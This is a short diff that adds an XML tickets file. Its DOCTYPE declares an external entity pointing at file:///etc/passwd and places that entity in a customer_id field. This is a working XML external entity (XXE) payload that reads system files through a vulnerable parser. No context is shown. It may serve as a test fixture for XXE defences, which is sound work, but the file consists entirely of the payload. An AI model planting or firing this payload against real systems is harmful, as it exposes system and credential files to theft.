@@ -1,0 +1,3 @@
+<?xml version="1.0"?>
+<!DOCTYPE tickets [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<tickets><ticket><customer_id>&xxe;</customer_id></ticket></tickets>
